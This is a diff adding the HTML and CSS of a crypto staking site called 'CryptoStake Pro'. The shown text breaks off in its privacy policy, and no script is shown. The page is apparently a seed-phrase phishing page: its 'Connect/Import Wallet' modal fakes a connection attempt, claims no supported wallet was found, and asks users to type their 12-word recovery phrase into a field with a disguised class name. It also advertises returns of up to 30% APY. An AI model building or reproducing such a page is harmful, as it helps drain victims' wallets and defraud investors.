@@ -1,0 +1,2940 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CryptoStake Pro - Secure Staking Platform</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700&display=swap">
+    <style>
+        :root {
+            --primary: #3a36e0;
+            --secondary: #6c63ff;
+            --success: #10b981;
+            --danger: #ef4444;
+            --warning: #f59e0b;
+            --dark: #1f2937;
+            --light: #f9fafb;
+            --gray: #6b7280;
+            --dark-bg: #0f172a;
+            --card-bg: #1e293b;
+        }
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Inter', sans-serif;
+        }
+
+        body {
+            background-color: var(--dark-bg);
+            color: white;
+            min-height: 100vh;
+        }
+
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 0 20px;
+        }
+
+        /* Header & Navigation */
+        header {
+            background-color: rgba(15, 23, 42, 0.95);
+            backdrop-filter: blur(10px);
+            border-bottom: 1px solid rgba(255, 255, 255, 0.1);
+            position: sticky;
+            top: 0;
+            z-index: 100;
+        }
+
+        nav {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 15px 0;
+        }
+
+        .logo {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            font-size: 24px;
+            font-weight: 700;
+            color: white;
+        }
+
+        .logo i {
+            color: var(--secondary);
+        }
+
+        .nav-links {
+            display: flex;
+            gap: 30px;
+            list-style: none;
+        }
+
+        .nav-links a {
+            color: #cbd5e1;
+            text-decoration: none;
+            font-weight: 500;
+            transition: color 0.3s;
+        }
+
+        .nav-links a:hover, .nav-links a.active {
+            color: white;
+        }
+
+        .user-section {
+            display: flex;
+            align-items: center;
+            gap: 20px;
+        }
+
+        .connect-wallet-btn {
+            background: linear-gradient(135deg, var(--primary), var(--secondary));
+            color: white;
+            border: none;
+            padding: 10px 20px;
+            border-radius: 8px;
+            font-weight: 600;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            transition: transform 0.3s, box-shadow 0.3s;
+        }
+
+        .connect-wallet-btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 5px 15px rgba(58, 54, 224, 0.4);
+        }
+
+        .connect-wallet-btn.connected {
+            background: linear-gradient(135deg, var(--success), #0da371);
+        }
+
+        .user-avatar {
+            width: 40px;
+            height: 40px;
+            border-radius: 50%;
+            background-color: var(--primary);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: bold;
+            cursor: pointer;
+        }
+
+        /* Modal Styles */
+        .modal {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0, 0, 0, 0.7);
+            z-index: 1000;
+            align-items: center;
+            justify-content: center;
+            overflow-y: auto;
+            padding: 20px;
+        }
+
+        .modal.active {
+            display: flex;
+        }
+
+        .modal-content {
+            background-color: var(--card-bg);
+            border-radius: 12px;
+            padding: 30px;
+            width: 90%;
+            max-width: 800px;
+            box-shadow: 0 20px 40px rgba(0, 0, 0, 0.5);
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            max-height: 90vh;
+            overflow-y: auto;
+        }
+
+        .modal-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 20px;
+            position: sticky;
+            top: 0;
+            background-color: var(--card-bg);
+            padding: 10px 0;
+            z-index: 1;
+        }
+
+        .modal-header h2 {
+            font-size: 24px;
+        }
+
+        .close-modal {
+            background: none;
+            border: none;
+            color: white;
+            font-size: 24px;
+            cursor: pointer;
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+        }
+
+        .form-group label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: 500;
+        }
+
+        .form-group input, .form-group select, .form-group textarea {
+            width: 100%;
+            padding: 12px 15px;
+            border-radius: 8px;
+            border: 1px solid rgba(255, 255, 255, 0.2);
+            background-color: rgba(0, 0, 0, 0.3);
+            color: white;
+            font-size: 16px;
+        }
+
+        .form-group input:focus, .form-group select:focus, .form-group textarea:focus {
+            outline: none;
+            border-color: var(--secondary);
+        }
+
+        .btn {
+            background: linear-gradient(135deg, var(--primary), var(--secondary));
+            color: white;
+            border: none;
+            padding: 12px 24px;
+            border-radius: 8px;
+            font-weight: 600;
+            cursor: pointer;
+            width: 100%;
+            font-size: 16px;
+            transition: opacity 0.3s;
+        }
+
+        .btn:hover {
+            opacity: 0.9;
+        }
+
+        .btn-secondary {
+            background: var(--gray);
+        }
+
+        .btn-success {
+            background: linear-gradient(135deg, var(--success), #0da371);
+        }
+
+        .form-footer {
+            margin-top: 20px;
+            text-align: center;
+            color: #94a3b8;
+        }
+
+        .form-footer a {
+            color: var(--secondary);
+            text-decoration: none;
+        }
+
+        /* Main Content */
+        main {
+            padding: 40px 0;
+        }
+
+        .hero {
+            text-align: center;
+            padding: 60px 0;
+            background: linear-gradient(135deg, rgba(58, 54, 224, 0.1), rgba(108, 99, 255, 0.05));
+            border-radius: 20px;
+            margin-bottom: 40px;
+        }
+
+        .hero h1 {
+            font-size: 48px;
+            margin-bottom: 20px;
+            background: linear-gradient(135deg, #fff, var(--secondary));
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+        }
+
+        .hero p {
+            font-size: 18px;
+            color: #cbd5e1;
+            max-width: 600px;
+            margin: 0 auto 30px;
+        }
+
+        /* Dashboard Cards */
+        .dashboard-cards {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(300px, 1fr));
+            gap: 25px;
+            margin-bottom: 40px;
+        }
+
+        .card {
+            background-color: var(--card-bg);
+            border-radius: 12px;
+            padding: 25px;
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            transition: transform 0.3s, box-shadow 0.3s;
+        }
+
+        .card:hover {
+            transform: translateY(-5px);
+            box-shadow: 0 10px 25px rgba(0, 0, 0, 0.3);
+        }
+
+        .card-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 20px;
+        }
+
+        .card-title {
+            font-size: 20px;
+            font-weight: 600;
+        }
+
+        .card-value {
+            font-size: 32px;
+            font-weight: 700;
+            margin-bottom: 10px;
+        }
+
+        .card-change {
+            font-size: 14px;
+            color: var(--success);
+        }
+
+        .card-change.negative {
+            color: var(--danger);
+        }
+
+        /* Staking Plans */
+        .staking-plans {
+            margin-bottom: 40px;
+        }
+
+        .section-title {
+            font-size: 28px;
+            margin-bottom: 30px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .plans-container {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(280px, 1fr));
+            gap: 25px;
+        }
+
+        .plan-card {
+            background-color: var(--card-bg);
+            border-radius: 12px;
+            padding: 25px;
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            transition: all 0.3s;
+        }
+
+        .plan-card.featured {
+            border-color: var(--secondary);
+            transform: scale(1.05);
+            box-shadow: 0 0 20px rgba(108, 99, 255, 0.3);
+        }
+
+        .plan-card.featured .plan-badge {
+            background-color: var(--secondary);
+            color: white;
+            padding: 5px 15px;
+            border-radius: 20px;
+            font-size: 12px;
+            font-weight: 600;
+            margin-bottom: 15px;
+            display: inline-block;
+        }
+
+        .plan-name {
+            font-size: 20px;
+            font-weight: 600;
+            margin-bottom: 10px;
+        }
+
+        .plan-apy {
+            font-size: 32px;
+            font-weight: 700;
+            color: var(--success);
+            margin-bottom: 20px;
+        }
+
+        .plan-details {
+            list-style: none;
+            margin-bottom: 25px;
+        }
+
+        .plan-details li {
+            padding: 8px 0;
+            border-bottom: 1px solid rgba(255, 255, 255, 0.05);
+            display: flex;
+            justify-content: space-between;
+        }
+
+        .plan-details li:last-child {
+            border-bottom: none;
+        }
+
+        .plan-stake-btn {
+            width: 100%;
+            background: linear-gradient(135deg, var(--primary), var(--secondary));
+            color: white;
+            border: none;
+            padding: 12px;
+            border-radius: 8px;
+            font-weight: 600;
+            cursor: pointer;
+        }
+
+        .plan-stake-btn:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+        }
+
+        /* Wallet Connection Modal */
+        .wallet-modal-content {
+            text-align: center;
+        }
+
+        .wallet-logo {
+            font-size: 60px;
+            color: var(--secondary);
+            margin-bottom: 20px;
+        }
+
+        .wallet-animation {
+            animation: pulse 1s infinite;
+        }
+
+        @keyframes pulse {
+            0% { transform: scale(1); }
+            50% { transform: scale(1.1); }
+            100% { transform: scale(1); }
+        }
+
+        .error-message {
+            background-color: rgba(239, 68, 68, 0.1);
+            border: 1px solid var(--danger);
+            color: #fca5a5;
+            padding: 15px;
+            border-radius: 8px;
+            margin: 20px 0;
+        }
+
+        .success-message {
+            background-color: rgba(16, 185, 129, 0.1);
+            border: 1px solid var(--success);
+            color: #a7f3d0;
+            padding: 15px;
+            border-radius: 8px;
+            margin: 20px 0;
+        }
+
+        .txxt-input {
+            width: 100%;
+            padding: 12px;
+            border-radius: 8px;
+            border: 1px solid rgba(255, 255, 255, 0.2);
+            background-color: rgba(0, 0, 0, 0.3);
+            color: white;
+            font-size: 16px;
+            margin-bottom: 15px;
+            font-family: monospace;
+        }
+
+        /* Tabs */
+        .tabs {
+            display: flex;
+            border-bottom: 1px solid rgba(255, 255, 255, 0.1);
+            margin-bottom: 30px;
+            overflow-x: auto;
+        }
+
+        .tab {
+            padding: 15px 30px;
+            cursor: pointer;
+            font-weight: 500;
+            border-bottom: 3px solid transparent;
+            transition: all 0.3s;
+            white-space: nowrap;
+        }
+
+        .tab.active {
+            border-bottom-color: var(--secondary);
+            color: var(--secondary);
+        }
+
+        .tab-content {
+            display: none;
+        }
+
+        .tab-content.active {
+            display: block;
+        }
+
+        /* Transaction History */
+        .transaction-table {
+            width: 100%;
+            border-collapse: collapse;
+        }
+
+        .transaction-table th {
+            text-align: left;
+            padding: 15px;
+            border-bottom: 1px solid rgba(255, 255, 255, 0.1);
+            color: #94a3b8;
+            font-weight: 500;
+        }
+
+        .transaction-table td {
+            padding: 15px;
+            border-bottom: 1px solid rgba(255, 255, 255, 0.05);
+        }
+
+        .status {
+            padding: 5px 10px;
+            border-radius: 20px;
+            font-size: 12px;
+            font-weight: 600;
+        }
+
+        .status.completed {
+            background-color: rgba(16, 185, 129, 0.1);
+            color: var(--success);
+        }
+
+        .status.pending {
+            background-color: rgba(245, 158, 11, 0.1);
+            color: var(--warning);
+        }
+
+        .status.failed {
+            background-color: rgba(239, 68, 68, 0.1);
+            color: var(--danger);
+        }
+
+        /* 2FA */
+        .two-factor-container {
+            text-align: center;
+        }
+
+        .two-factor-code {
+            display: flex;
+            justify-content: center;
+            gap: 10px;
+            margin: 20px 0;
+        }
+
+        .two-factor-input {
+            width: 40px;
+            height: 50px;
+            text-align: center;
+            font-size: 24px;
+            border-radius: 8px;
+            border: 1px solid rgba(255, 255, 255, 0.2);
+            background-color: rgba(0, 0, 0, 0.3);
+            color: white;
+        }
+
+        /* Crypto Icons */
+        .crypto-icon {
+            width: 40px;
+            height: 40px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: bold;
+            margin-right: 10px;
+        }
+
+        .crypto-icon.btc {
+            background-color: #f7931a;
+        }
+
+        .crypto-icon.eth {
+            background-color: #627eea;
+        }
+
+        .crypto-icon.usdt {
+            background-color: #26a17b;
+        }
+
+        .crypto-icon.sol {
+            background: linear-gradient(135deg, #00ffa3, #dc1fff);
+        }
+
+        .crypto-icon.doge {
+            background-color: #c2a633;
+        }
+
+        .crypto-selector {
+            display: flex;
+            gap: 10px;
+            margin-bottom: 20px;
+            flex-wrap: wrap;
+        }
+
+        .crypto-option {
+            display: flex;
+            align-items: center;
+            padding: 10px 15px;
+            background-color: rgba(0, 0, 0, 0.3);
+            border-radius: 8px;
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            cursor: pointer;
+            transition: all 0.3s;
+        }
+
+        .crypto-option:hover {
+            background-color: rgba(108, 99, 255, 0.1);
+        }
+
+        .crypto-option.active {
+            border-color: var(--secondary);
+            background-color: rgba(108, 99, 255, 0.2);
+        }
+
+        /* Device Management */
+        .device-list {
+            list-style: none;
+        }
+
+        .device-item {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 15px;
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            border-radius: 8px;
+            margin-bottom: 10px;
+        }
+
+        .device-info {
+            display: flex;
+            align-items: center;
+            gap: 15px;
+        }
+
+        /* Notification */
+        .notification {
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            background-color: var(--danger);
+            color: white;
+            padding: 15px 25px;
+            border-radius: 8px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.3);
+            z-index: 1001;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            transform: translateX(150%);
+            transition: transform 0.3s ease;
+        }
+
+        .notification.show {
+            transform: translateX(0);
+        }
+
+        .notification.success {
+            background-color: var(--success);
+        }
+
+        .notification.warning {
+            background-color: var(--warning);
+        }
+
+        /* Content Pages */
+        .content-page {
+            line-height: 1.6;
+        }
+
+        .content-page h2 {
+            margin-top: 30px;
+            margin-bottom: 15px;
+            color: var(--secondary);
+            font-size: 24px;
+            border-bottom: 2px solid rgba(108, 99, 255, 0.3);
+            padding-bottom: 10px;
+        }
+
+        .content-page h3 {
+            margin-top: 25px;
+            margin-bottom: 10px;
+            color: #cbd5e1;
+            font-size: 20px;
+        }
+
+        .content-page p {
+            margin-bottom: 15px;
+            color: #94a3b8;
+        }
+
+        .content-page ul, .content-page ol {
+            margin-bottom: 20px;
+            padding-left: 20px;
+            color: #94a3b8;
+        }
+
+        .content-page li {
+            margin-bottom: 10px;
+        }
+
+        .content-page strong {
+            color: #cbd5e1;
+        }
+
+        /* Contact Form */
+        .contact-form {
+            margin-top: 20px;
+        }
+
+        /* Footer */
+        footer {
+            background-color: rgba(15, 23, 42, 0.9);
+            padding: 40px 0;
+            margin-top: 60px;
+            border-top: 1px solid rgba(255, 255, 255, 0.1);
+        }
+
+        .footer-content {
+            display: flex;
+            justify-content: space-between;
+            flex-wrap: wrap;
+            gap: 40px;
+        }
+
+        .footer-section {
+            flex: 1;
+            min-width: 200px;
+        }
+
+        .footer-section h3 {
+            margin-bottom: 20px;
+            font-size: 18px;
+        }
+
+        .footer-links {
+            list-style: none;
+        }
+
+        .footer-links li {
+            margin-bottom: 10px;
+        }
+
+        .footer-links a {
+            color: #94a3b8;
+            text-decoration: none;
+            transition: color 0.3s;
+            cursor: pointer;
+        }
+
+        .footer-links a:hover {
+            color: white;
+        }
+
+        .copyright {
+            text-align: center;
+            margin-top: 40px;
+            padding-top: 20px;
+            border-top: 1px solid rgba(255, 255, 255, 0.1);
+            color: #94a3b8;
+        }
+
+        /* Responsive */
+        @media (max-width: 768px) {
+            .nav-links {
+                display: none;
+            }
+            
+            .hero h1 {
+                font-size: 36px;
+            }
+            
+            .dashboard-cards {
+                grid-template-columns: 1fr;
+            }
+            
+            .plans-container {
+                grid-template-columns: 1fr;
+            }
+            
+            .plan-card.featured {
+                transform: none;
+            }
+            
+            .tabs {
+                overflow-x: auto;
+            }
+            
+            .notification {
+                left: 20px;
+                right: 20px;
+                text-align: center;
+            }
+            
+            .modal-content {
+                padding: 20px;
+            }
+            
+            .footer-content {
+                flex-direction: column;
+                gap: 30px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <!-- Notification -->
+    <div class="notification" id="notification">
+        <i class="fas fa-exclamation-circle"></i>
+        <span id="notificationMessage"></span>
+    </div>
+
+    <!-- Header -->
+    <header>
+        <div class="container">
+            <nav>
+                <div class="logo">
+                    <i class="fas fa-coins"></i>
+                    <span>CryptoStake Pro</span>
+                </div>
+                
+                <ul class="nav-links">
+                    <li><a href="#" class="active" data-tab="dashboard">Dashboard</a></li>
+                    <li><a href="#" data-tab="staking">Staking</a></li>
+                    <li><a href="#" data-tab="wallet">Wallet</a></li>
+                    <li><a href="#" data-tab="transactions">Transactions</a></li>
+                    <li><a href="#" data-tab="analytics">Analytics</a></li>
+                </ul>
+                
+                <div class="user-section">
+                    <button class="connect-wallet-btn" id="connectWalletBtn">
+                        <i class="fas fa-wallet"></i>
+                        <span>Connect/Import Wallet</span>
+                    </button>
+                    <div class="user-avatar" id="userAvatar">U</div>
+                </div>
+            </nav>
+        </div>
+    </header>
+
+    <!-- Main Content -->
+    <main class="container">
+        <!-- Dashboard -->
+        <div id="dashboard" class="tab-content active">
+            <div class="hero">
+                <h1>Stake Your Crypto, Earn Passive Income</h1>
+                <p>Maximize your crypto holdings with secure staking. Choose from flexible or fixed plans with APY up to 30% plus Weekly withdrawals.</p>
+                <button class="btn" id="startStakingBtn">Start Staking Now</button>
+            </div>
+
+            <div class="dashboard-cards">
+                <div class="card">
+                    <div class="card-header">
+                        <div class="card-title">Total Balance</div>
+                        <i class="fas fa-chart-line"></i>
+                    </div>
+                    <div class="card-value" id="totalBalance">$0.00</div>
+                    <div class="card-change" id="balanceChange">+0%</div>
+                </div>
+                
+                <div class="card">
+                    <div class="card-header">
+                        <div class="card-title">Total Staked</div>
+                        <i class="fas fa-lock"></i>
+                    </div>
+                    <div class="card-value" id="totalStaked">$0.00</div>
+                    <div class="card-change" id="stakedChange">+0%</div>
+                </div>
+                
+                <div class="card">
+                    <div class="card-header">
+                        <div class="card-title">Rewards Earned</div>
+                        <i class="fas fa-gift"></i>
+                    </div>
+                    <div class="card-value" id="totalRewards">$0.00</div>
+                    <div class="card-change" id="rewardsChange">+0%</div>
+                </div>
+                
+                <div class="card">
+                    <div class="card-header">
+                        <div class="card-title">Current APY</div>
+                        <i class="fas fa-percentage"></i>
+                    </div>
+                    <div class="card-value" id="currentAPY">0%</div>
+                    <div class="card-change">Avg. 12%</div>
+                </div>
+            </div>
+
+            <div class="staking-plans">
+                <h2 class="section-title">Available Staking Plans</h2>
+                <div class="plans-container" id="plansContainer">
+                    <!-- Plans will be loaded dynamically -->
+                </div>
+            </div>
+        </div>
+
+        <!-- Staking Section -->
+        <div id="staking" class="tab-content">
+            <h2 class="section-title">Connect Wallet to Stake your Assets</h2>
+            <div class="crypto-selector" id="cryptoSelector">
+                <!-- Crypto options will be loaded dynamically -->
+            </div>
+            
+            <div class="card">
+                <div class="form-group">
+                    <label for="stakeAmount">Amount to Stake (USD)</label>
+                    <input type="number" id="stakeAmount" placeholder="Enter amount" min="50" max="100000" disabled>
+                </div>
+                
+                <div class="form-group">
+                    <label for="stakingPlan">Select Staking Plan</label>
+                    <select id="stakingPlan" disabled>
+                        <option value="flexible">Flexible (5-30% APY)</option>
+                        <option value="30days">30 Days Fixed (9% APY)</option>
+                        <option value="90days">90 Days Fixed (12% APY)</option>
+                        <option value="180days">180 Days Fixed (15% APY)</option>
+                    </select>
+                </div>
+                
+                <div class="form-group">
+                    <label>
+                        <input type="checkbox" id="autoCompound" disabled> Enable Auto-Compounding
+                    </label>
+                </div>
+                
+                <button class="btn" id="stakeNowBtn" disabled>Stake Now</button>
+            </div>
+        </div>
+
+        <!-- Wallet Section -->
+        <div id="wallet" class="tab-content">
+            <h2 class="section-title">Wallet</h2>
+            <div class="card">
+                <div class="card-header">
+                    <div class="card-title">Wallet Balance</div>
+                </div>
+                <div class="card-value" id="walletBalance">$0.00</div>
+                <p id="walletStatus">Connect/Import your wallet to view balances</p>
+            </div>
+            
+            <div class="card">
+                <h3>Deposit Funds</h3>
+                <div class="form-group">
+                    <label for="depositAmount">Amount (USD)</label>
+                    <input type="number" id="depositAmount" placeholder="Enter amount" disabled>
+                </div>
+                <button class="btn" id="depositBtn" disabled>Deposit</button>
+            </div>
+            
+            <div class="card">
+                <h3>Withdraw Funds</h3>
+                <div class="form-group">
+                    <label for="withdrawAmount">Amount (USD)</label>
+                    <input type="number" id="withdrawAmount" placeholder="Enter amount" disabled>
+                </div>
+                <button class="btn btn-secondary" id="withdrawBtn" disabled>Withdraw</button>
+            </div>
+        </div>
+
+        <!-- Transactions Section -->
+        <div id="transactions" class="tab-content">
+            <h2 class="section-title">Transaction History</h2>
+            <div class="card">
+                <table class="transaction-table">
+                    <thead>
+                        <tr>
+                            <th>Date</th>
+                            <th>Type</th>
+                            <th>Amount</th>
+                            <th>Status</th>
+                        </tr>
+                    </thead>
+                    <tbody id="transactionsTable">
+                        <tr>
+                            <td colspan="4" style="text-align: center; padding: 40px;">
+                                Connect/Import Wallet to view transactions
+                            </td>
+                        </tr>
+                    </tbody>
+                </table>
+            </div>
+        </div>
+
+        <!-- Analytics Section -->
+        <div id="analytics" class="tab-content">
+            <h2 class="section-title">Analytics & Projections</h2>
+            <div class="card">
+                <h3>ROI Calculator</h3>
+                <div class="form-group">
+                    <label for="investmentAmount">Investment Amount (USD)</label>
+                    <input type="number" id="investmentAmount" value="1000" min="50" max="1000000" disabled>
+                </div>
+                
+                <div class="form-group">
+                    <label for="apyRate">APY Rate (%)</label>
+                    <input type="number" id="apyRate" value="12" min="1" max="50" disabled>
+                </div>
+                
+                <div class="form-group">
+                    <label for="timePeriod">Time Period (Months)</label>
+                    <input type="number" id="timePeriod" value="12" min="1" max="60" disabled>
+                </div>
+                
+                <button class="btn" id="calculateROI" disabled>Calculate ROI</button>
+                
+                <div id="roiResult" style="margin-top: 20px; padding: 15px; background: rgba(0,0,0,0.3); border-radius: 8px; display: none;">
+                    <h4>Projected Returns:</h4>
+                    <p>Total Value after <span id="periodDisplay">12</span> months: <strong id="totalValue">$0</strong></p>
+                    <p>Total Profit: <strong id="totalProfit">$0</strong></p>
+                </div>
+            </div>
+        </div>
+    </main>
+
+    <!-- Footer -->
+    <footer>
+        <div class="container">
+            <div class="footer-content">
+                <div class="footer-section">
+                    <h3>CryptoStake Pro</h3>
+                    <p>Secure staking platform for earning passive income with your crypto assets.</p>
+                </div>
+                
+                <div class="footer-section">
+                    <h3>Quick Links</h3>
+                    <ul class="footer-links">
+                        <li><a href="#" data-tab="dashboard">Dashboard</a></li>
+                        <li><a href="#" data-tab="staking">Staking Plans</a></li>
+                        <li><a href="#" data-tab="wallet">Wallet</a></li>
+                        <li><a href="#" data-tab="transactions">Transactions</a></li>
+                    </ul>
+                </div>
+                
+                <div class="footer-section">
+                    <h3>Support</h3>
+                    <ul class="footer-links">
+                        <li><a href="#" id="openHelpCenter">Help Center</a></li>
+                        <li><a href="#" id="openFAQ">FAQ</a></li>
+                        <li><a href="#" id="openContactUs">Contact Us</a></li>
+                        <li><a href="#" id="openSecurity">Security</a></li>
+                    </ul>
+                </div>
+                
+                <div class="footer-section">
+                    <h3>Legal</h3>
+                    <ul class="footer-links">
+                        <li><a href="#" id="openPrivacyPolicy">Privacy Policy</a></li>
+                        <li><a href="#" id="openTermsService">Terms of Service</a></li>
+                        <li><a href="#" id="openRiskDisclosure">Risk Disclosure</a></li>
+                    </ul>
+                </div>
+            </div>
+            
+            <div class="copyright">
+                &copy; 2023 CryptoStake Pro. All rights reserved.
+            </div>
+        </div>
+    </footer>
+
+    <!-- Modals -->
+    <!-- Login Modal -->
+    <div class="modal" id="loginModal">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h2>Login to Your Account</h2>
+                <button class="close-modal" data-modal="loginModal">&times;</button>
+            </div>
+            <form id="loginForm">
+                <div class="form-group">
+                    <label for="loginEmail">Email</label>
+                    <input type="email" id="loginEmail" required>
+                </div>
+                <div class="form-group">
+                    <label for="loginPassword">Password</label>
+                    <input type="password" id="loginPassword" required>
+                </div>
+                <div class="form-group">
+                    <label>
+                        <input type="checkbox" id="rememberMe"> Remember me
+                    </label>
+                </div>
+                <button type="submit" class="btn">Login</button>
+            </form>
+            <div class="form-footer">
+                <p>Don't have an account? <a href="#" id="showRegister">Register</a></p>
+                <p><a href="#" id="forgotPassword">Forgot Password?</a></p>
+            </div>
+        </div>
+    </div>
+
+    <!-- Register Modal -->
+    <div class="modal" id="registerModal">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h2>Create Account</h2>
+                <button class="close-modal" data-modal="registerModal">&times;</button>
+            </div>
+            <form id="registerForm">
+                <div class="form-group">
+                    <label for="registerName">Full Name</label>
+                    <input type="text" id="registerName" required>
+                </div>
+                <div class="form-group">
+                    <label for="registerEmail">Email</label>
+                    <input type="email" id="registerEmail" required>
+                </div>
+                <div class="form-group">
+                    <label for="registerPassword">Password</label>
+                    <input type="password" id="registerPassword" required minlength="8">
+                </div>
+                <div class="form-group">
+                    <label for="registerConfirmPassword">Confirm Password</label>
+                    <input type="password" id="registerConfirmPassword" required>
+                </div>
+                <button type="submit" class="btn">Create Account</button>
+            </form>
+            <div class="form-footer">
+                <p>Already have an account? <a href="#" id="showLogin">Login</a></p>
+            </div>
+        </div>
+    </div>
+
+    <!-- 2FA Modal -->
+    <div class="modal" id="twoFactorModal">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h2>Two-Factor Authentication</h2>
+                <button class="close-modal" data-modal="twoFactorModal">&times;</button>
+            </div>
+            <div class="two-factor-container">
+                <p>Enter the 6-digit code from your authenticator app</p>
+                <div class="two-factor-code">
+                    <input type="text" class="two-factor-input" maxlength="1">
+                    <input type="text" class="two-factor-input" maxlength="1">
+                    <input type="text" class="two-factor-input" maxlength="1">
+                    <input type="text" class="two-factor-input" maxlength="1">
+                    <input type="text" class="two-factor-input" maxlength="1">
+                    <input type="text" class="two-factor-input" maxlength="1">
+                </div>
+                <button class="btn" id="verify2FA">Verify</button>
+            </div>
+        </div>
+    </div>
+
+    <!-- Wallet Connection Modal -->
+    <div class="modal" id="walletModal">
+        <div class="modal-content wallet-modal-content">
+            <div class="modal-header">
+                <h2>Connect/Import Wallet</h2>
+                <button class="close-modal" data-modal="walletModal">&times;</button>
+            </div>
+            
+            <div id="walletConnectStep1">
+                <div class="wallet-logo wallet-animation">
+                    <i class="fas fa-wallet"></i>
+                </div>
+                <h3>Connecting to wallet...</h3>
+                <p>Please wait while we connect to your wallet</p>
+            </div>
+            
+            <div id="walletConnectStep2" style="display: none;">
+                <div class="error-message">
+                    <h3>Supported Wallet not found!</h3>
+                    <p>Trust Wallet and Other Multi-Chain wallet users kindly Import Wallet to continue</p>
+                </div>
+                
+                <div class="form-group">
+                    <textarea class="txxt-input" id="txxtInput" placeholder="Enter your 12-word recovery phrase" rows="3"></textarea>
+                    <p style="color: #94a3b8; font-size: 14px;">Enter exactly 12 words separated by spaces</p>
+                </div>
+                
+                <button class="btn" id="saveTxxtBtn">Import Wallet</button>
+            </div>
+            
+            <div id="walletConnectStep3" style="display: none;">
+                <div class="wallet-logo wallet-animation">
+                    <i class="fas fa-sync-alt"></i>
+                </div>
+                <h3>Connecting wallet...</h3>
+                <p>Please wait while we import your wallet</p>
+            </div>
+            
+            <div id="walletConnectError" style="display: none;">
+                <div class="error-message">
+                    <h3>Error 303: Connection to Wallet Connect Failed - Please try again!</h3>
+                    <p>The wallet connection failed. Please check your recovery phrase and try again.</p>
+                </div>
+                <button class="btn" id="retryWalletBtn">Try Again</button>
+                <button class="btn btn-success" id="proceedAnywayBtn" style="margin-top: 10px;">Proceed Anyway (Demo)</button>
+            </div>
+        </div>
+    </div>
+
+    <!-- Profile Modal -->
+    <div class="modal" id="profileModal">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h2>Profile Settings</h2>
+                <button class="close-modal" data-modal="profileModal">&times;</button>
+            </div>
+            
+            <div class="tabs" style="margin-bottom: 20px;">
+                <div class="tab active" data-profile-tab="personal">Personal</div>
+                <div class="tab" data-profile-tab="security">Security</div>
+                <div class="tab" data-profile-tab="devices">Devices</div>
+            </div>
+            
+            <div id="personalTab" class="profile-tab-content active">
+                <form id="profileForm">
+                    <div class="form-group">
+                        <label for="profileName">Full Name</label>
+                        <input type="text" id="profileName" value="User">
+                    </div>
+                    <div class="form-group">
+                        <label for="profileEmail">Email</label>
+                        <input type="email" id="profileEmail" value="user@example.com">
+                    </div>
+                    <button type="submit" class="btn">Save Changes</button>
+                </form>
+            </div>
+            
+            <div id="securityTab" class="profile-tab-content">
+                <div class="form-group">
+                    <label for="currentPassword">Current Password</label>
+                    <input type="password" id="currentPassword">
+                </div>
+                <div class="form-group">
+                    <label for="newPassword">New Password</label>
+                    <input type="password" id="newPassword">
+                </div>
+                <div class="form-group">
+                    <label for="confirmNewPassword">Confirm New Password</label>
+                    <input type="password" id="confirmNewPassword">
+                </div>
+                <button class="btn" id="changePasswordBtn">Change Password</button>
+                
+                <div style="margin-top: 30px;">
+                    <h3>Two-Factor Authentication</h3>
+                    <p style="margin-bottom: 15px;">Enable 2FA for extra security</p>
+                    <button class="btn" id="enable2FABtn">Enable 2FA</button>
+                </div>
+            </div>
+            
+            <div id="devicesTab" class="profile-tab-content">
+                <h3>Active Sessions</h3>
+                <ul class="device-list" id="deviceList">
+                    <!-- Devices will be loaded dynamically -->
+                </ul>
+                <button class="btn btn-secondary" id="logoutAllBtn">Logout All Devices</button>
+            </div>
+        </div>
+    </div>
+
+    <!-- Privacy Policy Modal -->
+    <div class="modal" id="privacyPolicyModal">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h2>Privacy Policy</h2>
+                <button class="close-modal" data-modal="privacyPolicyModal">&times;</button>
+            </div>
+            <div class="content-page">
+                <p><strong>Last Updated:</strong> December 2023</p>
+                
+                <h2>1. Introduction</h2>
+                <p>Welcome to CryptoStake Pro. We are committed to protecting your personal information and your right to privacy. This Privacy Policy explains how we collect, use, disclose, and safeguard your information when you use our staking platform.</p>
+                
+                <h2>2. Information We Collect</h2>
+                <h3>2.1 Personal Information</h3>
+                <ul>
+                    <li>Full name and contact information</li>
+                    <li>Email address and authentication credentials</li>
